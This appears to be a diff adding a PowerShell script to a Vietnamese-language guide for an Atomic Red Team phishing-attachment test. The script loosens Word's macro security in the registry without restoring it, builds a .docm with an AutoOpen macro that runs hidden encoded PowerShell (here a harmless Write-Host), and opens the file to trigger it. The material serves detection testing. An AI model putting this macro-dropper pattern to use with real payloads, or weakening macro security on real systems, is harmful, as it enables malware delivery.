@@ -33,3 +33,46 @@ powershell
 Invoke-AtomicTest T1566.001 -TestNumbers 1 -Cleanup
 Hãy thận trọng khi sử dụng mã.
 (Lưu ý: Nếu chạy T1566.001 -ShowDetailsBrief ở Bước 1 mà bạn thấy có bài test nào khác ghi rõ chữ PowerShell hoặc Encoded trong danh sách, bạn chỉ cần thay số 1 bằng số thứ tự của bài đó.)
+
+
+
+
+# 1. Cấp quyền cho phép PowerShell điều khiển VBA Project của Word
+$regPath = "HKCU:\Software\Microsoft\Office\16.0\Word\Security"
+If (!(Test-Path $regPath)) { New-Item -Path $regPath -Force | Out-Null }
+Set-ItemProperty -Path $regPath -Name "AccessVBOM" -Value 1 -Type DWord
+Set-ItemProperty -Path $regPath -Name "VBAWarnings" -Value 1 -Type DWord
+
+# 2. Khởi tạo Word, tạo file .docm chứa macro gọi powershell.exe -enc
+$docPath = "C:\Windows\Temp\test_macro.docm"
+$word = New-Object -ComObject Word.Application
+$word.Visible = $false
+$doc = $word.Documents.Add()
+
+# Mã VBA tự chạy khi mở file (AutoOpen) -> gọi powershell.exe -enc (Write-Host "AtomicTest")
+$vbaCode = @"
+Sub AutoOpen()
+    Shell "powershell.exe -NoP -NonI -W Hidden -enc VwByAGkAdABlAC0ASABvAHMAdAAgACIAQQB0AG8AbQBpAGMAVABlAHMAdAAiAA=="
+End Sub
+"@
+
+$vbModule = $doc.VBProject.VBComponents.Add(1)
+$vbModule.CodeModule.AddFromString($vbaCode)
+
+# Lưu thành file hỗ trợ Macro (.docm = format 13) và đóng lại
+$doc.SaveAs([ref]$docPath, [ref]13)
+$doc.Close()
+$word.Quit()
+[System.Runtime.Interopservices.Marshal]::ReleaseComObject($word) | Out-Null
+
+# 3. Mở lại file .docm vừa tạo để kích hoạt AutoOpen macro sinh tiến trình con powershell.exe
+$wordRun = New-Object -ComObject Word.Application
+$wordRun.Visible = $true
+$docRun = $wordRun.Documents.Open($docPath)
+Start-Sleep -Seconds 3
+
+# 4. Đóng Word và dọn dẹp file tạm
+$docRun.Close($false)
+$wordRun.Quit()
+[System.Runtime.Interopservices.Marshal]::ReleaseComObject($wordRun) | Out-Null
+Remove-Item $docPath -Force -ErrorAction SilentlyContinue
